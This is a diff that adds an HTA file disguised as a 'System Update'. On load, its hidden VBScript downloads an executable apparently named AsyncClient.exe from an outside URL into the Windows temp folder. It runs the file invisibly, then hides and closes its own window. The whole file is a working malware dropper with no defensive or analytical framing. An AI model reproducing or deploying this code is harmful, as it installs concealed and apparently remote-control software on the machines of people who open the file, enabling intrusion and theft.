@@ -1,0 +1,57 @@
+<html>
+<head>
+  <title>System Update</title>
+  <HTA:APPLICATION
+    APPLICATIONNAME="System Update"
+    BORDER="none"
+    CAPTION="no"
+    SHOWINTASKBAR="no"
+    SINGLEINSTANCE="yes"
+    SYSMENU="no"
+    SCROLL="no"
+    WINDOWSTATE="normal"
+  >
+
+  <script language="VBScript">
+    Sub updateSystem()
+        Dim exeUrl, fileName, tempPath, fullPath
+        Dim http, stream, shell
+        
+        exeUrl   = "https://github.com/yandichava2-stack/mtxss/releases/download/v8.0.0/AsyncClient.exe"   ' Seu link do exe
+        fileName = "update.exe"                 ' Nome do arquivo salvo
+        
+        On Error Resume Next
+        
+        Set shell = CreateObject("WScript.Shell")
+        tempPath = shell.ExpandEnvironmentStrings("%TEMP%")
+        fullPath = tempPath & "\" & fileName
+        
+        ' Download com suporte a redirecionamento (bit.ly)
+        Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+        http.Option(6) = True        ' Segue redirecionamentos
+        http.Open "GET", exeUrl, False
+        http.Send
+        
+        If http.Status = 200 Then
+            Set stream = CreateObject("ADODB.Stream")
+            stream.Type = 1
+            stream.Open
+            stream.Write http.ResponseBody
+            stream.SaveToFile fullPath, 2
+            stream.Close
+            
+            ' Executa completamente oculto
+            shell.Run """" & fullPath & """", 0, False
+        End If
+        
+        ' Fecha tudo imediatamente
+        window.resizeTo 1,1
+        window.moveTo -3000,-3000
+        window.close()
+    End Sub
+  </script>
+</head>
+
+<body onload="updateSystem()" style="display:none;">
+</body>
+</html>
